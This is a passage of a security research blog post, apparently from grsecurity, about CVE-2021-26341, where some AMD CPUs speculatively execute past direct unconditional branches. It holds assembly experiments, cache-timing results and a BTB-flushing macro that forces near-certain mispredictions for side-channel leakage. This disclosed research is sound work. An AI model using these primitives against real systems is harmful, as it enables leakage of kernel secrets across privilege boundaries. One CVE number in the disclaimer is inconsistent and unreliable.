@@ -1,0 +1,1372 @@
+# The AMD Branch (Mis)predictor Part 2: Where No CPU has Gone Before (CVE-2021-26341)
+
+By Pawel Wieczorkiewicz
+
+March 8, 2022
+
+## Introduction
+
+This is another blog article describing results of our AMD CPU branch predictor research. This time we present the technical details of the AMD CPU branch predictor behavior with direct unconditional branches. This research resulted in the discovery of a new vulnerability, CVE-2021-26341 [[1]](https://www.amd.com/en/corporate/product-security/bulletin/amd-sb-1026), which we will discuss in detail in this article. As usual, we will focus on technical aspects of the vulnerability, mitigations suggested by AMD, and aspects of exploitation.
+
+Finally, we will demonstrate a simplified example of how the vulnerability could be used to break KASLR with an unprivileged eBPF program gadget and what a potentially existing code gadget could look like.
+
+Once again, this article is highly technical with plenty of empirical data presented in the form of diagrams, charts and listings. An intermediate level of understanding the microarchitectural details of modern CPUs is assumed. Whenever applicable, a brief introduction to the discussed topics or a reference to the related material is provided. *Too much for you? Not a problem, check our [final remarks](#final-remarks) section for a TL;DR.*
+
+We strongly recommend reading our previous article [[2]](https://grsecurity.net/amd_branch_mispredictor_just_set_it_and_forget_it) discussing the AMD CPU branch predictor behavior with conditional branches. There is a lot of relevant material already covered there that is only briefly mentioned here.
+
+This article, similar to the previous one, is also constructed using a FAQ-like document structure, where topics are gradually presented following the actual research progress.
+
+Enjoy a story of how an attempt to save one byte of code resulted in growing the size of all binaries everywhere in the x86 world. A story of an unusual and counter-intuitive CPU behavior, where actual PoCs demonstrate the consequences of certain CPUs executing dead code.
+
+### Disclaimer
+
+Before publication of these discoveries, which were made prior to the discoveries in our previous blog post, we responsibly disclosed our findings to the AMD PSIRT team on Oct 15th 2021. A few weeks later, after our encrypted reports stopped getting rejected by AMD's spam filters, the AMD team had reproduced and acknowledged the vulnerability by assigning CVE-2021-2634. Our team agreed to an initial embargo date of Feb 8th 2022 and then an extended embargo deadline of March 8th 2022 in order to allow affected upstream projects sufficient time to develop fixes.
+
+## What's this about?
+
+The story began on Oct 1st 2021. An ordinary Friday for many, but not for me. It was my very first day at a new job for Open Source Security, Inc. Excited and a little bit frightened, I started the day by looking for my first task. To my positive surprise, the task was already there, waiting for me. Moreover, it was the kind of task I like the most: "Verify speculation safety of a potential optimization for the RAP return hash sequence." If you want to learn more about RAP (Reuse Attack Protector), please have a look at [[3]](https://pax.grsecurity.net/docs/PaXTeam-H2HC15-RAP-RIP-ROP.pdf), where the PaX Team explains the functionality with details. Here, to provide some context, I will just mention that RAP is a PaX/grsecurity software-based CFI (Control Flow Integrity) solution with low overhead and no special hardware support requirements. The RAP functionality uses RAP hash sequences to support its CFI enforcement. The RAP hash sequences for providing backward-edge CFI are placed at all relevant call sites and look like this:
+
+``` x86asm
+2ba8:      eb 0d                   jmp    2bb7 <xfs_da_grow_inode_int+0x77>
+2baa:      48 b8 4d 36 6b e6 ff ff ff ff   movabs $0xffffffffe66b364d,%rax
+2bb4:      cc                      int3
+2bb5:      cc                      int3
+2bb6:      cc                      int3
+2bb7:      e8 00 00 00 00          callq  2bbc <xfs_da_grow_inode_int+0x7c>
+```
+
+The RAP return hash sequence is embedded in the form of a `MOVABS` instruction for readability and debugging purposes, followed by a sequence of one-byte `INT3` instructions (padding) to ensure the RAP return hash is at a fixed offset relative to the following `CALL` instruction. The RAP return hash checking sequence in the callee then is able to check for a correct hash at an offset of -16 bytes from the return address for the `CALL`. Therefore, each call site begins with a direct unconditional jump to the actual `CALL` instruction, thereby ignoring the embedded hash sequence (since it's RAP metadata, not code). Notice that the `MOVABS` instruction takes 10 bytes and as such transfers an 8-byte immediate operand into `%rax` register.
+
+The idea was to use a 1-byte shorter variant of the `MOVABS` instruction, like this:
+
+``` x86asm
+2ba8:      eb 0c                   jmp    2bb6 <xfs_da_grow_inode_int+0x76>
+2baa:      a0 4d 36 6b e6 ff ff ff ff   movabs 0xffffffffe66b364d,%al
+2bb3:      cc                      int3
+2bb4:      cc                      int3
+2bb5:      cc                      int3
+2bb6:      e8 00 00 00 00          callq  2bbc <xfs_da_grow_inode_int+0x7c>
+```
+
+While saving a single byte (when multiplied by several thousands of augmented call sites, it becomes a non-negligible space saving optimization), it has an additional side-effect: the `MOVABS` instruction now performs a memory load from a direct address (the RAP return hash value) into the `%al` register. This should not be a problem, because this is essentially dead code that never executes architecturally. But what if it executes speculatively? We would certainly not want that. So that was my task: verify that the code following direct unconditional branches never executes (even speculatively).
+
+As I already mentioned in my previous blog article, I usually begin such experiments by implementing a simple and easily portable test using KTF (Kernel Test Framework [[4]](https://github.com/KernelTestFramework/ktf)), which I created a while ago with exactly such purposes in mind. KTF makes it easy to re-run the experiments in many different execution environments (bare-metal or virtualized) and comes with a few well-tested cache-based side-channel primitives, which makes speculative execution research a bit less tedious.
+
+Honestly, I did not expect to find any speculative execution traces past a direct unconditional branch. After all, why would a CPU speculate past such a branch? Everything is there to correctly and readily predict the target location, which is part of the instruction itself and there is no condition to evaluate.
+
+Hence, I implemented the test code for the experiment as follows:
+
+#### Experiment 1
+
+``` x86asm
+0. clflush (CACHE_LINE_ADDR)     ; flush the cache line out of cache hierarchy to get a clean state
+1. mfence                        ; make sure the cache line is really out
+
+2. jmp END_LABEL                 ; goto END_LABEL
+3. movabs CACHE_LINE_ADDR, %al   ; memory load to the flushed cache line; it never executes architecturally
+4. END_LABEL:
+
+5. measure CACHE_LINE_ADDR access time
+```
+
+I ran the code ten times in a loop of 100k iterations and counted all low-latency accesses to `CACHE_LINE_ADDR`, which were indicating a speculatively executed memory load. This is what I got:
+
+```
+CPU: Intel(R) Core(TM) i9-10980XE CPU @ 3.00GHz
+Baseline: 200
+CL0,Iterations
+  0,100000
+  0,100000
+  0,100000
+  0,100000
+  0,100000
+  0,100000
+  0,100000
+  0,100000
+  0,100000
+  0,100000
+Total: 0
+```
+
+The column *CL0* (and *CL1* in later experiments) represents the number of times the measurement cache line has been speculatively loaded (i.e. the number of speculative executions of the load) during *Iterations* number of main loop iterations, for each of the ten executions. The *Total* is the sum of all the speculative executions that occurred. *Baseline* is the average number of CPU ticks it takes to access memory data from cache.
+
+Nothing to see here, everything as expected. Let's try the same experiment on an AMD CPU:
+
+```
+CPU: AMD EPYC 7601 32-Core Processor                
+Baseline: 200
+CL0,Iterations
+  1,100000
+  1,100000
+  1,100000
+  1,100000
+  1,100000
+  0,100000
+  1,100000
+  1,100000
+  1,100000
+  1,100000
+Total: 9
+```
+
+I was not expecting this. A few irregular occurrences would indicate some noise in the channel and a perfect regularity would indicate the experiment has a systematic flaw, like: unmasked regular interrupts triggering a cache conflict with the cache oracle cache line, a sibling hyper-thread activity, a miscalculated baseline or any other typical error crippling the experiment.
+
+To get more confidence for the results, I disabled interrupts for the critical section with `cli`/`sti` instructions and added another non-colliding measurement cache line to measure both of the cache lines independently during the experiment runtime. Any incorrectly detected signal on the two cache lines would indicate a problem with the test code or cache noise.
+
+#### Experiment 2
+
+``` x86asm
+0. mov CACHE_LINE_0_ADDR, %rsi   ; memory address 0 whose access latency allows to observe the speculative execution
+1. mov CACHE_LINE_1_ADDR, %rbx   ; memory address 1 whose access latency allows to observe the speculative execution
+2. clflush (%rsi)
+3. clflush (%rbx)                ; flush both cache lines out of cache hierarchy to get a clean state
+4. mfence                        ; make sure the cache lines are really out
+
+5. jmp END_LABEL                 ; goto END_LABEL
+6. mov (%rsi / %rbx), %rax       ; memory load to the flushed cache line; it never executes architecturally
+7. END_LABEL:
+
+8. measure CACHE_LINE_0/1_ADDR access time
+```
+
+I ran this code again in a loop of 100k iterations twice, each time using a different cache line at location 6. This is what I got for `%rsi` (`CL0`) and `%rbx` (`CL1`):
+
+```
+CPU: AMD EPYC 7601 32-Core Processor 
+Baseline: 200
+CL0,CL1,Iterations
+  1,  0,100000
+  1,  0,100000
+  1,  0,100000
+  1,  0,100000
+  1,  0,100000
+  1,  0,100000
+  1,  0,100000
+  1,  0,100000
+  1,  0,100000
+  1,  0,100000
+Total: 10
+  0,  1,100000
+  0,  1,100000
+  0,  0,100000
+  0,  0,100000
+  0,  1,100000
+  0,  1,100000
+  0,  1,100000
+  0,  1,100000
+  0,  1,100000
+  0,  0,100000
+Total: 7
+```
+
+The results clearly indicate that something is off with the AMD CPU. But, does it really mispredict direct unconditional branches and speculate past them into the following dead code? It was somewhat hard to believe, so I quickly ran the experiments on a few AMD and Intel CPUs I had access to.
+
+All Intel CPUs I ran the above experiment on yielded **zero** mispredictions whatsoever for any of the tested cache lines. All results looked like this:
+
+```
+CPU: Intel(R) Core(TM) i9-10980XE CPU @ 3.00GHz
+Baseline: 189
+CL0,CL1,Iterations
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+Total: 0
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+Total: 0
+```
+
+When executed on a few AMD CPUs of different generations and microarchitectures, I noticed that all Zen1 and Zen2 microarchitectures I had access to were affected (i.e. the direct unconditional branches get mispredicted). However, the Zen3 microarchitecture CPUs did not display any mispredictions at all.
+
+Apparently, the Zen3 microarchitecture received a significant upgrade and redesign of its branch prediction unit (BPU), which effectively eliminated the flaw and rendered the Zen3 microarchitecture immune to the vulnerability. Later, AMD PSIRT confirmed that this indeed had been the case. Sadly, the exact technical details of the redesign are not publicly known, hence it is hard to comment on what exactly the fix was and whether it was accidental or intentional.
+
+### Is it really speculative execution past a direct unconditional branch!?
+
+Now, to be absolutely certain about the type of CPU (mis)behavior observed here, I decided to conduct a quick counter-example experiment.
+
+We can simply put a serializing instruction right after the branch to stop any potential speculative execution and thereby obtain an indirect proof of the speculative execution nature of the memory load in question. When the speculative execution is immediately stopped, there should be no observable signal at all.
+
+I ran the following code the same way as previous experiments:
+
+#### EXPERIMENT 3
+
+``` x86asm
+0. mov CACHE_LINE_0_ADDR, %rsi   ; memory address 0 whose access latency allows to observe the speculative execution
+1. mov CACHE_LINE_1_ADDR, %rbx   ; memory address 1 whose access latency allows to observe the speculative execution
+2. clflush (%rsi)
+3. clflush (%rbx)                ; flush both cache lines out of cache hierarchy to get a clean state
+4. mfence                        ; make sure the cache lines are really out
+
+5. jmp END_LABEL                 ; goto END_LABEL
+6. lfence                        ; on AMD lfence can be set to dispatch serializing mode, which stops speculation
+7. mov (%rsi / %rbx), %rax       ; memory load to the flushed cache line; it never executes architecturally
+8. END_LABEL:
+
+9. measure CACHE_LINE_0/1_ADDR access time
+```
+
+The result:
+
+```
+CPU: AMD EPYC 7601 32-Core Processor                
+Baseline: 200
+CL0,CL1,Iterations
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+Total: 0
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+Total: 0
+```
+
+No signal as anticipated.
+
+At this point, it is clear that **some AMD CPUs** can mispredict direct unconditional branches and speculatively execute the following code. Furthermore, similar misbehavior has been neither reproduced nor observed on any Intel CPUs I tried.
+
+Sadly, this meant that the RAP return hash sequence space optimization cannot be applied without unwanted speculative execution side-effects. The idea had to be dropped.
+
+### Are direct calls also affected?
+
+Since they are also direct unconditional branches (with extra side-effects like pushing a return address onto the stack), they very likely are. Let's find out.
+
+I ran the following code the same way as previous experiments on both Intel and AMD CPUs:
+
+#### Experiment 4
+
+``` x86asm
+0. mov CACHE_LINE_0_ADDR, %rsi   ; memory address 0 whose access latency allows to observe the speculative execution
+1. mov CACHE_LINE_1_ADDR, %rbx   ; memory address 1 whose access latency allows to observe the speculative execution
+2. clflush (%rsi)
+3. clflush (%rbx)                ; flush both cache lines out of cache hierarchy to get a clean state
+4. mfence                        ; make sure the cache lines are really out
+
+5. call END_LABEL                ; goto END_LABEL and push return address (location 6) onto the stack
+6. mov (%rsi / %rbx), %rax       ; memory load to the flushed cache line; it never executes architecturally
+7. END_LABEL:
+8. add $0x8, %rsp                ; adjust stack pointer to ignore the return address on the stack
+
+9. measure CACHE_LINE_0/1_ADDR access time
+```
+
+The results I got for AMD:
+
+```
+CPU: AMD EPYC 7601 32-Core Processor 
+Baseline: 200
+CL0,CL1,Iterations
+  1,  0,100000
+  0,  0,100000
+  0,  0,100000
+  1,  0,100000
+  1,  0,100000
+  1,  0,100000
+  0,  0,100000
+  1,  0,100000
+  1,  0,100000
+  0,  0,100000
+Total: 6
+  0,  1,100000
+  0,  1,100000
+  0,  1,100000
+  0,  1,100000
+  0,  1,100000
+  0,  1,100000
+  0,  1,100000
+  0,  1,100000
+  0,  1,100000
+  0,  0,100000
+Total: 9
+```
+
+The results I got for Intel:
+
+```
+CPU: Intel(R) Core(TM) i9-10980XE CPU @ 3.00GHz
+Baseline: 189
+CL0,CL1,Iterations
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+Total: 0
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+Total: 0
+```
+
+As suspected, the direct calls are also affected on some AMD CPUs and there seems to be no significant difference in the misprediction rate comparing to the direct unconditional jumps. After running the above experiment on all the available machines (Intel and AMD), I concluded that the behavior of the branch predictor and its misprediction rate for both direct calls and jumps is indeed similar.
+
+From now on I will not differentiate between direct unconditional jumps and calls and will use the common term *direct unconditional branch* to refer to either of them.
+
+### What about backward direct unconditional branches?
+
+So far, the experiments have been focusing only on forward direct unconditional branches. But it would be interesting to see if there is any difference in the BPU behavior when dealing with backward direct unconditional branches. Let's find out.
+
+Similar to the previous experiments, I ran this one ten times in a loop of 100k iterations using the following backward direct unconditional branch code construct:
+
+#### EXPERIMENT 5
+
+``` x86asm
+0. mov CACHE_LINE_0_ADDR, %rsi   ; memory address 0 whose access latency allows to observe the speculative execution
+1. mov CACHE_LINE_1_ADDR, %rbx   ; memory address 1 whose access latency allows to observe the speculative execution
+2. clflush (%rsi)
+3. clflush (%rbx)                ; flush both cache lines out of cache hierarchy to get a clean state
+4. mfence                        ; make sure the cache lines are really out
+
+5. jmp BRANCH_LABEL              ; go to the backward branch
+6. RETURN_LABEL:                 ; this is the backward branch target 
+7. jmp END_LABEL                 ; go to the measurements
+
+8. ALIGN 64                      ; This alignment construct serves the purpose of isolating the backward
+9. lfence                        ; branch from the earlier branches. This is important, because the density 
+A. ud2                           ; of branches per cache line matters. Also, the lfence instruction stops
+B. ALIGN 64                      ; speculation past the initial two unconditional branches.
+
+C. BRANCH_LABEL:
+D. jmp RETURN_LABEL              ; goto RETURN_LABEL
+E. mov (%rsi / %rbx), %rax       ; memory load to the flushed cache line; it never executes architecturally
+F. END_LABEL:
+
+10. measure CACHE_LINE_0/1_ADDR access time
+```
+
+Result:
+
+```
+CPU: AMD EPYC 7601 32-Core Processor                
+Baseline: 200
+CL0,CL1,Iterations
+  1,  0,100000
+  1,  0,100000
+  1,  0,100000
+  1,  0,100000
+  1,  0,100000
+  1,  0,100000
+  1,  0,100000
+  1,  0,100000
+  1,  0,100000
+  1,  0,100000
+Total: 10
+  0,  1,100000
+  0,  1,100000
+  0,  1,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  0,100000
+  0,  1,100000
+  0,  1,100000
+Total: 5
+```
+
+The signal with a fairly similar pattern is clearly there. After running the experiment on a few other Zen1 and Zen2 CPUs, I collected further evidence that the **direction of an unconditional direct branch does not affect the misprediction rate**.
+
+I also ran the experiment on a few Zen3 and Intel CPUs, where I again did not observe any mispredictions at all.
+
+## What CPUs have you tested this on?
+
+As seen in the below chart, we have performed experiments on:
+
+- AMD EPYC 7601 32-Core (Zen1 Server)
+- AMD EPYC 7742 64-Core (Zen2 Server)
+- AMD EPYC 7R13 48-Core (Zen3 Server)
+- AMD Ryzen Threadripper 1950X (Zen2 Client)
+- AMD Ryzen 5 5600G with Radeon Graphics (Zen3 Client)
+- Intel(R) Core(TM) i7-3770S (Ivy Bridge Client)
+- Intel(R) Core(TM) i9-10980XE (Cascade Lake Client)
+- Intel(R) Xeon(R) CPU E5-2670 0 (Sandy Bridge EP Server)
+- Intel(R) Xeon(R) CPU E5-2695 v4 (Broadwell Server)
+- Intel(R) Xeon(R) Gold 6258R (Cascade Lake Server)
+
+![](https://grsecurity.net/amd_mispredictor_part_2/noflush.svg)
+
+## Is it another instance of Straight-Line Speculation?
+
+Yes, it is. As also confirmed by AMD, their Zen1 and Zen2 microarchitectures are susceptible to a new variant of Straight-Line Speculation (SLS), where the CPU can speculatively execute past a direct unconditional branch. AMD also assigned a dedicated CVE to this vulnerability: CVE-2021-26341.
+
+## What is Straight-Line Speculation (SLS)?
+
+Straight-Line Speculation was coined by Arm as a result of Google SafeSide project research (CVE-2020-13844) [[5]](https://www.phoronix.com/scan.php?page=news_item&px=Arm-Straight-Line-Speculation). Please refer to the Arm whitepaper about Straight-Line Speculation [[6]](https://developer.arm.com/support/arm-security-updates/speculative-processor-vulnerability/downloads/straight-line-speculation) for more details. Arm described SLS as a speculative execution past an unconditional change in the control flow: "*Straight-line speculation would involve the processor speculatively executing the next instructions linearly in memory past the unconditional change in control flow*".
+
+However, in Arm's whitepaper, SLS has been only observed on **indirect** unconditional control flow changes. Shortly after, it was discovered that "some x86 CPUs" are also susceptible to the indirect unconditional control flow change SLS. This basically meant that on both Arm and "some x86 CPUs", indirect unconditional branch instructions like `JMP/CALL %REG`, `JMP/CALL *%REG` and `RET` could open a short speculative window where the CPU executes past them. It should be noted that even prior to the SLS paper, some x86 CPUs were known to speculate past at least `RET` instructions, as both Microsoft Windows and grsecurity's RAP retpoline plugin implemented `INT3` speculation traps after them.
+
+With this work I discovered that on some AMD CPUs (Zen1 and Zen2, apparently the mysterious "some x86 CPUs"), SLS can also occur on **direct** unconditional control flow changes. This means that **all direct and indirect unconditional branch instructions like `JMP`, `CALL` and `RET` can be speculated over on affected CPUs**.
+
+### What about Arm CPUs?
+
+In Arm's Straight-Line Speculation whitepaper [[6]](https://developer.arm.com/support/arm-security-updates/speculative-processor-vulnerability/downloads/straight-line-speculation), it is explicitly stated that direct unconditional branch instructions did not trigger SLS:
+
+> B, BL  
+> Arm has been unable to demonstrate straight-line speculation past these instructions and believes no action is required.
+
+I have not spent time researching Arm CPUs for this work, so we have to take Arm's word for it, though I certainly encourage other researchers to reproduce and confirm the above statement.
+
+## Why would a BPU mispredict a direct unconditional branch?
+
+It is an interesting question. After all, the direct unconditional branches should be hypothetically easier for a BPU to deal with than other types of control-flow changing instructions. The direct unconditional branch instructions always have a static target, which is usually encoded as part of the instruction itself and they are always taken. Hence, there is no need for any condition evaluation and related taken/not-taken predictions. Since the target of the branch is also readily available, what is causing the misprediction?
+
+Before answering that, I strongly recommend reading my previous blog article about AMD branch predictor and its conditional branches (mis)behavior [[2]](https://grsecurity.net/amd_branch_mispredictor_just_set_it_and_forget_it). Especially the sections discussing the AMD branch predictor ("How does the AMD branch predictor work?"). A lot of the following material assumes the reader is already familiar with the concepts.
+
+In my previous article I discuss why and where the process of identifying and predicting branches occurs (the frontend of the CPU, which has to keep up with supplying new instructions to the backend). Upon a branch, however, it is problematic for the frontend to select the location in memory for the next instruction to fetch. In addition, because the branch instructions are evaluated in the backend, the frontend's BPU has to predict **both** the condition **and** the target. This means that **all** branches must be predicted by the BPU including the direct unconditional branches. If the BPU mispredicts, the backend will eventually realize that, flush the pipeline and trigger a re-steer of the frontend in order to resume the work with the correct instructions.
+
+This means that direct unconditional branches can also be mispredicted by the BPU. When such a branch is mispredicted, the CPU's frontend has no choice but continue supplying the instructions directly following the branch (hence the straight-line speculation) to the backend for execution.
+
+Because the direct unconditional branches are always taken, the misprediction has to have something to do with the **target** address prediction. Which in turn means that the Branch Target Buffer component of the affected BPUs is likely involved in the misprediction. Since the frontend does not evaluate the branch instruction (the backend does), it has to look up the branch target address in the BTB in order to start fetching instructions according to the execution control flow. But what happens when there is no BTB entry available for a given direct unconditional branch?
+
+We already know that AMD's BPU mispredicts conditional branches as not-taken when there is a missing entry in the BTB (see the previous blog [[2]](https://grsecurity.net/amd_branch_mispredictor_just_set_it_and_forget_it)). The *AMD Software Optimization Guide* [[7]](https://developer.amd.com/wp-content/resources/56305.zip) states: ***"Conditional branches that have not yet been discovered to be taken are not marked in the BTB. These branches are implicitly predicted not-taken."***. I believe we can extend this statement to also cover the direct and indirect unconditional branches: **If there is no entry in the BTB (or Return Address Stack (RAS) for `RET` instructions) for a given unconditional branch, the branch will be mispredicted and SLS might occur.**
+
+Let's check the hypothesis.
+
+## Is a missing BTB entry causing the direct unconditional branch misprediction?
+
+To find out, I will simply flush the entire BTB using the method already described in the previous blog article:
+
+``` x86asm
+.macro flush_btb NUMBER
+    .align 64      ; start at a cache-line size aligned address
+    .rept \NUMBER  ; repeat the code between .rept and .endr directives a NUMBER of times
+        jmp 1f     ; first unconditional jump
+        .rept 30   ; half-cache-line-size padding
+            nop  
+        .endr    
+1:      jmp 2f     ; second unconditional jump
+        .rept 29   ; full cache-line-size padding
+            nop  
+        .endr    
+2:      nop      
+    .endr        
+.endm
+```
+
+I modified the code of my earlier experiment to include the above code snippet, like this:
+
+#### Experiment 6
+
+``` x86asm
+0. mov CACHE_LINE_0_ADDR, %rsi   ; memory address 0 whose access latency allows to observe the speculative execution
+1. mov CACHE_LINE_1_ADDR, %rbx   ; memory address 1 whose access latency allows to observe the speculative execution
+2. flush_btb 8192                ; flush entire BTB of 8192 entries
+3. clflush (%rsi)
+4. clflush (%rbx)                ; flush both cache lines out of cache hierarchy to get a clean state
+5. mfence                        ; make sure the cache lines are really out
+
+6. jmp END_LABEL                 ; goto END_LABEL
+7. mov (%rsi / %rbx), %rax       ; memory load to the flushed cache line; it never executes architecturally
+8. END_LABEL:
+
+9. measure CACHE_LINE_0/1_ADDR access time
+```
+
+After running the code in a loop of 10k iterations (because the BTB flushing code takes time to execute), I got the expected results:
+
+```
+CPU: AMD EPYC 7601 32-Core Processor                
+Baseline: 200
+CL0,CL1,Iterations
+9991,  0,10000
+9993,  0,10000
+9997,  0,10000
+9997,  0,10000
+9991,  0,10000
+9997,  0,10000
+9986,  0,10000
+9995,  0,10000
+9999,  0,10000
+9999,  0,10000
+Total: 99955
+  0,9998,10000
+  0,9995,10000
+  0,9999,10000
+  0,9995,10000
+  0,9993,10000
+  0,9998,10000
+  0,9999,10000
+  0,9998,10000
+  0,9999,10000
+  0,9999,10000
+Total: 99973
+```
+
+As the results show, the misprediction rate reached an incredible level of 99.9% and remained stable throughout all the iterations.
+
+### What does it mean?
+
+**It means we can easily and nearly 100% reliably make affected AMD CPUs mispredict any (even direct) unconditional branch and trigger SLS past it. All we need to do is make sure the corresponding BTB entry is not present upon the branch execution.**
+
+In the below chart I collected misprediction rates observed on all Intel and AMD CPUs I tested this on.
+
+![](https://grsecurity.net/amd_mispredictor_part_2/flush.svg)
+
+### Have you looked at cross-hyper-thread BTB entry evictions?
+
+Yes, I did. Below is the experiment I ran to quantify the cross-hyper-thread BTB flushing induced misprediction rate of direct unconditional branches.
+
+I ran the following code on two co-located logical CPUs:
+
+- The code executing on thread 2 constantly flushes the shared portion of the BTB.
+- The code executing on thread 1 runs a loop of 100k iterations ten times.
+
+#### Experiment 7
+
+Thread 1:
+
+``` x86asm
+0. mov CACHE_LINE_0_ADDR, %rsi   ; memory address 0 whose access latency allows to observe the speculative execution
+1. mov CACHE_LINE_1_ADDR, %rbx   ; memory address 1 whose access latency allows to observe the speculative execution
+2. clflush (%rsi)
+3. clflush (%rbx)                ; flush both cache lines out of cache hierarchy to get a clean state
+4. mfence                        ; make sure the cache lines are really out
+
+5. jmp END_LABEL                 ; goto END_LABEL
+6. mov (%rsi / %rbx), %rax       ; memory load to the flushed cache line; it never executes architecturally
+7. END_LABEL:
+
+8. measure CACHE_LINE_0/1_ADDR access time
+```
+
+Thread 2:
+
+``` x86asm
+1. LOOP:
+2. flush_btb 8192                ; flush entire BTB of 8192 entries
+3. jmp LOOP
+```
+
+The result:
+
+```
+CPU: AMD Ryzen 3 4300G with Radeon Graphics
+Baseline: 200
+CL0,CL1,Iterations
+252,  0,100000
+ 83,  0,100000
+252,  0,100000
+251,  0,100000
+263,  0,100000
+252,  0,100000
+ 17,  0,100000
+159,  0,100000
+251,  0,100000
+256,  0,100000
+Total: 2036
+  0,246,100000
+  0,258,100000
+  0, 95,100000
+  0,179,100000
+  0,255,100000
+  0,191,100000
+  0,115,100000
+  0,254,100000
+  0,249,100000
+  0,258,100000
+Total: 2100
+```
+
+Just for a reference, I also executed the experiment on the same two logical CPUs, where the thread 1 was identical and the thread 2 was executing an infinite empty loop (i.e. without deliberate BTB flushing). Obtained results showed fairly similar patterns to those of the experiment 2.
+
+The above results confirm that the BTB component is competitively shared between the sibling hyper-threads of a core (i.e. colliding subsets of BTB entries can be flushed cross-thread) and that the cross-hyper-thread BTB flushing noticeably and reliably increases the direct unconditional branches misprediction rate. Based on the results, the misprediction rate induced by a cross-hyper-thread BTB flushing can be estimated to be in a range of 0.2% - 0.3%.
+
+It might be an interesting research opportunity to come up with more efficient cross-hyper-thread BTB flushing schemes and compare resulting misprediction rates.
+
+The charts below present the collected results of the above experiment executed on various AMD and Intel CPUs.
+
+![](https://grsecurity.net/amd_mispredictor_part_2/crossflush.svg)
+
+## The speculation window should be very short, what can you do with it?
+
+That is indeed the case. The direct unconditional branch speculation window is significantly shorter than the speculative window resulting from the misprediction of a conditional branch described in the previous article.
+
+In my experiments, I could not get the speculative window to cover more than 16 bytes of x86 instructions. In addition, I quickly noticed that the alignment of the unconditional branch being speculated over within its cache line matters. These, somewhat unexpected, speculative window constraints make more sense when we look at the *AMD Software Optimization Guide* [[7]](https://developer.amd.com/wp-content/resources/56305.zip) section "Instruction Fetch and Decode":
+
+"*The processor fetches instructions from the instruction cache in 32-byte naturally aligned blocks. The processor can perform an instruction block fetch every cycle. The fetch unit sends these bytes to the decode unit through a 20 entry Instruction Byte Queue (IBQ), each entry holding **16 instruction bytes**. [...] The decode unit scans two of these windows in a given cycle, decoding a maximum of four instructions. [...] **The pick window is 32 bytes, aligned on a 16-byte boundary**. Having 16 byte aligned branch targets gets maximum picker throughput and avoids end-of-cacheline short op cache (OC) entries. [...]*"
+
+There is also the following figure 1. in section "Cache Line, Fetch and Data Type Widths":
+
+![](https://grsecurity.net/amd_mispredictor_part_2/cacheline.png)
+
+Naturally, I was observing the longest speculative window, when the unconditional branch instruction was 16-byte aligned and correspondingly shorter otherwise. Apparently, as the empirical observations suggest, when the BPU mispredicts the branch resulting in the fall-through SLS behavior due to a missing BTB entry, there is a limit on the number of decoded instructions (uops) that can escape to the backend's execution units. In my experiments, I managed to speculatively execute up to 8 simple and short x86 instructions, whose total length must be within the 16-byte range limit.
+
+This is however not the only limitation. The frontend gets re-steered much quicker when it mispredicts the unconditional branch. Only the uops that successfully escape get executed, provided they find their available execution units in time. In the *AMD Software Optimization Guide* [[7]](https://developer.amd.com/wp-content/resources/56305.zip) section "Execution Units" we can see:
+
+"*The processor contains **4 integer execution pipes**. There are **four ALUs** capable of all integer operations with the exception of multiplies, divides, and CRC which are dedicated to **one ALU each**."*
+
+In my experiments, I indeed observed that congestion on the available execution units prevents more complex or competing uops from getting speculatively executed under SLS. Therefore, one needs to pick the instruction to be executed carefully. In practice, especially without control of the branch alignment, this reduces the speculative window to 4-5 simple x86 instructions (with an average of 12 bytes of the sum of the instructions' lengths).
+
+Moreover, there is a limit to the number of memory load and store instructions that can get executed. In the *AMD Software Optimization Guide* [[7]](https://developer.amd.com/wp-content/resources/56305.zip) section "Execution Units" we can also see:
+
+"*There are 3 AGUs for address generation. Two of them (AGU0/AGU1) can generate load addresses, while all three (AGU0/AGU1/AGU2) can generate store addresses.*"
+
+I confirmed the above statement by not being able to observe more than two memory load instructions executed under SLS.
+
+There is also a much more severe limitation. As confirmed by AMD and also by my experiments, **no memory load can return data to the dependent uops within the speculative window in time** (with a little caveat, that I will discuss later). This means that constructing a Spectre v1 gadget for instance, fully confined to the speculative window, is not feasible. This in turn means that **the secret data has to be already architecturally loaded from memory or otherwise readily available in a GPR** (General Purpose Register).
+
+**The memory loads, however, do get scheduled and can perform a cache line fetch into the cache hierarchy**. This means that they do leave architecturally-observable traces of their speculative execution. This makes it possible to leak bits of information whenever secret data is available to the SLS uops or to construct a cache oracle.
+
+A similar principle applies to memory stores: they do not leave architecturally observable traces in the cache hierarchy, but they can make the data being stored available in the Store Buffer.
+
+### Does the secret really have to be in a GPR?
+
+Not necessarily. I observed that the memory loads executed under SLS are capable of providing data to the dependent uops within the SLS speculation window as soon as there was a corresponding memory store executed previously (architecturally or speculatively). This is possible thanks to the Store-to-Load Forwarding (STLF) feature of modern CPUs.
+
+In the *AMD Software Optimization Guide* [[7]](https://developer.amd.com/wp-content/resources/56305.zip) section "Load-Store Unit" we can also see:
+
